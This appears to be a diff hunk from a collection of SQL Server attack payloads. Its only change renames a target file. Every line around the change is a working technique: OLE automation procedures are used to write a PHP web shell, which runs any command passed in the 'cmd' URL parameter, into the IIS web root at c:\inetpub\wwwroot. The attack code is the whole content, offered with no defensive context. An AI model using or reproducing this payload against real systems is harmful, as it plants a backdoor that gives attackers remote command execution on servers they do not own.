@@ -132,7 +132,7 @@ RECONFIGURE
 DECLARE @OLE INT
 DECLARE @FileID INT
 EXECUTE sp_OACreate 'Scripting.FileSystemObject', @OLE OUT
-EXECUTE sp_OAMethod @OLE, 'OpenTextFile', @FileID OUT, 'c:\inetpub\wwwroot\shell.php', 8, 1
+EXECUTE sp_OAMethod @OLE, 'OpenTextFile', @FileID OUT, 'c:\inetpub\wwwroot\webshell.php', 8, 1
 EXECUTE sp_OAMethod @FileID, 'WriteLine', Null, '<?php echo shell_exec($_GET["cmd"]);?>'
 EXECUTE sp_OADestroy @FileID
 EXECUTE sp_OADestroy @OLE
